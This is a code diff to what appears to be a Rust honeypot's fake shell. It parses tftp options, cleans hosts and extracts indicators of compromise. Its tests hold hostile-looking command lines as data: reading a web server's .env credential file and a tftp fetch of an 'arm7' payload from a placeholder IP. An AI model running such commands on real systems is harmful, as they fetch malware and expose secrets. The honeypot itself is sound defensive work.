@@ -685,13 +685,17 @@ impl FakeShell {
                 i += 2;
                 continue;
             }
+            if args[i] == "-l" && i + 1 < args.len() {
+                i += 2;
+                continue;
+            }
             if !args[i].starts_with('-') && host.is_none() {
                 host = Some(args[i].clone());
             }
             i += 1;
         }
 
-        if let Some(h) = host {
+        if let Some(h) = host.as_deref().and_then(ioc::clean_tftp_host) {
             let val = match &remote_file {
                 Some(f) => format!("tftp://{}/{}", h, f.trim_start_matches('/')),
                 None => format!("tftp://{}", h),
@@ -901,5 +905,9 @@ mod tests {
         let canary_res = shell.execute_line("cat /var/www/html/.env");
         assert!(canary_res.canary_triggered);
         assert!(canary_res.output.contains("AKIAIOSFODNN7HONEY01"));
+
+        let tftp_res = shell.execute_line("tftp -g -l .x -r arm7 198.51.100.9");
+        assert_eq!(tftp_res.extracted_iocs.len(), 1);
+        assert_eq!(tftp_res.extracted_iocs[0].value, "tftp://198.51.100.9/arm7");
     }
 }
